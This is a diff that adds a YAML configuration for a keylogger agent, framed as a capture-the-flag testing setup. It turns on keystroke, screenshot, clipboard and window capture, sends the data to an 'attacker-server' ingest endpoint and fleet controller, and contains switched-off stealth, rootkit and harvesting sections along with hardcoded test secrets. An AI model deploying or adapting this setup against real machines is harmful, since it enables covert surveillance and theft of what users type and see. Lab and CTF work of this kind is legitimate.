@@ -1,0 +1,96 @@
+# Safe Testing Configuration for CTF KeyLogger
+# This config is designed for isolated testing environments
+
+encryption:
+  enabled: true
+  mode: "e2e"
+  e2e:
+    # Generate keys using: python -m server.run --generate-keys
+    server_public_key: "REPLACED_BY_DOCKER_TEST_SETUP"
+    key_rotation_hours: 24
+
+transport:
+  method: "http"
+  http:
+    url: "http://attacker-server:8000/ingest"  # Docker service name
+    auth_token: "test-auth-token-for-ctf-development-only"
+    timeout: 10
+    retry_count: 3
+    retry_delay: 5
+
+  # Failover chain (disabled for testing)
+  failover_enabled: false
+
+stealth:
+  enabled: false  # Disable for easier testing
+  level: "low"
+
+  # Individual subsystems (all disabled for testing)
+  process_masking: false
+  filesystem_cloak: false
+  detection_awareness: false
+  memory_cloak: false
+  timing_jitter: false
+
+fleet:
+  enabled: true
+  auth:
+    jwt_secret: "test-jwt-secret-for-ctf-development-only"
+    allow_default_secret: true
+  agent:
+    controller_url: "http://attacker-server:8080/api/v1/fleet"
+    agent_id: "test-agent-001"
+    heartbeat_interval: 30
+
+capture:
+  keyboard:
+    enabled: true
+    max_buffer: 50
+
+  screenshot:
+    enabled: true
+    interval: 30
+    quality: 85
+
+  clipboard:
+    enabled: true
+    poll_interval: 5
+
+  window:
+    enabled: true
+    track_focus: true
+
+  mouse:
+    enabled: false  # Generates too much data in tests
+
+  audio:
+    enabled: false  # Requires actual audio hardware
+
+# Harvesting disabled for basic testing
+harvest:
+  enabled: false
+
+# Rootkit disabled for safe testing
+rootkit:
+  enabled: false
+
+# Offline sync configuration
+sync:
+  enabled: true
+  mode: "interval"
+  interval_seconds: 60
+  max_batch_size: 100
+  checkpoint:
+    enabled: true
+    retention_hours: 24
+
+# Logging for debugging
+general:
+  log_level: "INFO"
+  log_file: "/app/logs/agent.log"
+
+# Storage configuration
+storage:
+  sqlite_path: "/app/data/agent.db"
+  max_size_mb: 100
+  purge_sent_after_seconds: 86400
